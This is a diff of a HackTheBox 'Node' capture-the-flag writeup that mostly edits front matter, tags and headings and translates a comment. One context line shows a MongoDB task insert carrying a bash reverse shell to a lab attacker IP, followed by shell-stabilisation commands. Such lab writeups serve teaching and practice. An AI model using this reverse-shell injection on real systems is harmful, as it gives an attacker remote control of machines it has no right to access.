@@ -1,9 +1,25 @@
-﻿---
+---
 description: >-
-  Node HackTheBox Medium Linux machine writeup covering information leakage, API
-  enumeration, hash cracking, and Cracking ZIP file, with practical commands,
-  foothold analysis, and privilege escalation n
+  Node HackTheBox Medium Linux machine writeup covering Information Leakage, API Enumeration,
+  Cracking Hashes, Cracking ZIP file, with practical enumeration, exploitation, foothold, and
+  privilege escalation notes.
 icon: linux
+tags:
+  - ctf-writeup
+  - hackthebox
+  - hackthebox-machine
+  - linux
+  - medium
+  - node
+  - information-leakage
+  - api-enumeration
+  - cracking-hashes
+  - cracking-zip-file
+  - backup-download-stored-credentials
+  - mongodb-enumeration
+  - suid-backup-binary-exploitation-dynamic-analysis
+  - penetration-testing
+  - privilege-escalation
 layout:
   width: default
   title:
@@ -19,7 +35,7 @@ layout:
   metadata:
     visible: true
   tags:
-    visible: true
+    visible: false
   actions:
     visible: true
 ---
@@ -37,11 +53,11 @@ layout:
 * Cracking ZIP file
 * Backup Download - Stored credentials
 * MongoDB Enumeration
-* Mongo Task Injection - Command Injection /[User Pivoting]
+* Mongo Task Injection - Command Injection (User Pivoting)
 * SUID Backup Binary Exploitation - Dynamic Analysis
 {% endhint %}
 
-## Recognition
+## Reconnaissance
 
 **Workspace Setup:**
 
@@ -319,7 +335,7 @@ db.tasks.insert({  cmd: "bash -c 'bash -i >&/dev/tcp/10.10.14.30/443 0>&1'"})
 
 ```bash
 script /dev/null -c bash
-#contrôle Z
+# Ctrl+Z
 
 stty raw -echo; fg
 reset xterm
